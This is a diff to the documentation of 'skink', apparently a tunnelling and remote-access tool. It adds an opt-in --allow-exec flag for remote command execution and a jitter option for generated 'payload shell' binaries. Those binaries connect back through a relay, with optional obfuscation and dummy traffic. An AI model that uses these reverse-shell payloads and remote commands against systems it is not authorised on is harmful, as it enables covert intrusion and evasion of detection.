@@ -441,14 +441,21 @@ bypass_routes:
 
 ### Remote exec through relay
 
+**Prerequisite:** The relay must be started with `--allow-exec` (off by default).
+
 ```bash
+# On the relay (VPS):
+skink --pass SECRET relay --tunnel-port 9090 --allow-exec
+
+# On the client:
 skink exec --server relay:9090 -- ls -la /etc
 skink exec --server relay:9090 -- cat /etc/os-release
 skink exec --server relay:9090 -- id
 ```
 
 Commands run on the relay (or tunnel target). Structured JSON response with
-stdout, stderr, and exit code. Uses yamux `EXEC|` prefix streams.
+stdout, stderr, and exit code. Uses yamux `EXEC|` prefix streams. Without
+`--allow-exec` on the relay, exec returns `{"error":"exec disabled on this relay"}`.
 
 ### Docker deployment
 
@@ -801,9 +808,9 @@ skink payload shell --relay relay:9090 --pass SECRET \
 # Obfuscate with garble (-literals -tiny -seed=random)
 skink payload shell --relay relay:9090 --pass SECRET --garble
 
-# Custom subdomain and heartbeat
+# Custom subdomain, heartbeat, and jitter
 skink payload shell --relay relay:9090 --pass SECRET \
-  --subdomain myshell --heartbeat 60 --dummy-traffic 30s
+  --subdomain myshell --heartbeat 60 --jitter 0.5 --dummy-traffic 30s
 ```
 
 The generated binary connects back through the relay on execution.
